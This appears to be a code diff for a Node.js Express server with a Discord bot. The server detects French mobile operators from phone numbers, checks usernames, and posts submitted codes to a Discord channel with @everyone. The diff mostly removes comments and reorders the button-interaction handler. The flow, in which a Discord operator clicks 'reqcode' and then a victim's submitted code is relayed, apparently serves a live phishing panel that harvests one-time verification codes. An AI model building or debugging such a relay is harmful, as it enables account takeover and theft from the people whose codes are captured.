@@ -5,10 +5,9 @@ const crypto = require("crypto");
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// ═══ Store des sessions en mémoire ═══
 const sessions = new Map();
 
-// ═══ Détection opérateur mobile français ═══
+// ═══ Détection opérateur ═══
 function detectOperator(phone) {
   let p = String(phone || "").replace(/[^0-9]/g, "");
   if (p.startsWith("33")) p = "0" + p.slice(2);
@@ -49,7 +48,6 @@ function discordRelative(secondsAgo) {
   return `<t:${now - secondsAgo}:R>`;
 }
 
-// ═══ Discord helpers ═══
 async function discordRequest(method, endpoint, body) {
   const token = process.env.DISCORD_BOT_TOKEN;
   if (!token) return null;
@@ -74,16 +72,13 @@ async function discordRequest(method, endpoint, body) {
   }
 }
 
-// ═══ CONSTRUCTION DES COMPOSANTS (MESSAGE 1) ═══
 function buildComponents(session) {
-  // Le Container avec le titre "Numéro" et le séparateur
   const inner = [
     { type: 10, content: `## <:noel:1578801733365403801> Numéro <:noel:1578801733365403801>` },
     { type: 14, divider: true, spacing: 1 },
     { type: 10, content: session.message }
   ];
   
-  // Les boutons
   const buttons = [
     {
       type: 2,
@@ -101,7 +96,6 @@ function buildComponents(session) {
     }
   ];
   
-  // On retourne le container PUIS la rangée de boutons (type 1)
   return [
     { type: 17, components: inner },
     { type: 1, components: buttons }
@@ -130,7 +124,6 @@ async function editSessionMessage(session) {
   );
 }
 
-// ═══ Vérification signature Ed25519 Discord ═══
 function verifyDiscordSignature(req) {
   const signature = req.headers["x-signature-ed25519"];
   const timestamp = req.headers["x-signature-timestamp"];
@@ -157,7 +150,6 @@ function verifyDiscordSignature(req) {
   }
 }
 
-// ═══ Middlewares ═══
 app.set("trust proxy", true);
 
 app.use(express.json({
@@ -166,7 +158,6 @@ app.use(express.json({
 
 app.use(express.static(__dirname));
 
-// ═══ Routes API ═══
 app.post("/api/check-username", async (req, res) => {
   const username = String(req.body?.username || "").trim();
   if (username.length < 3) {
@@ -249,12 +240,9 @@ app.post("/api/code", async (req, res) => {
             type: 17,
             components: [
               { type: 10, content: `@everyone\n` },
-              
               { type: 10, content: `## <:noel:1578801733365403801> Code <:noel:1578801733365403801>` },
               { type: 14, divider: true, spacing: 1 },
-              
               { type: 10, content: s.message },
-              
               { type: 14, divider: true, spacing: 2 },
               { type: 10, content: `<:valide:1578831495047544862> **Code :** \`${code}\`` }
             ]
@@ -274,7 +262,7 @@ app.post("/api/reset", (req, res) => {
   return res.json({ success: true });
 });
 
-// ═══ Endpoint interactions Discord (boutons) ═══
+// ═══ Endpoint interactions Discord (CORRIGÉ) ═══
 app.post("/api/discord/interactions", async (req, res) => {
   if (!verifyDiscordSignature(req)) {
     return res.status(401).json({ error: "invalid signature" });
@@ -290,22 +278,15 @@ app.post("/api/discord/interactions", async (req, res) => {
     const customId = interaction.data?.custom_id || "";
     const [action, sessionId] = customId.split(":");
 
-    const session = sessions.get(sessionId);
-    if (!session) {
-      return res.json({
-        type: 4,
-        data: { content: "❌ Session introuvable ou expirée.", flags: 64 }
-      });
-    }
-
-    if (session.actionLocked) {
-      return res.json({
-        type: 4,
-        data: { content: "🔒 Cette session a déjà été verrouillée.", flags: 64 }
-      });
-    }
-
+    // 1. ON RÉPOND À DISCORD TOUT DE SUITE (en 1ms) POUR ÉVITER LE TIMEOUT
     res.json({ type: 6 });
+
+    // 2. ON FAIT LE TRAVAIL EN ARRIÈRE-PLAN APRÈS
+    const session = sessions.get(sessionId);
+    
+    if (!session || session.actionLocked) {
+      return; // Si la session n'existe plus, on ne fait rien (mais on a déjà répondu à Discord)
+    }
 
     if (action === "reqcode") {
       session.status = "accept";
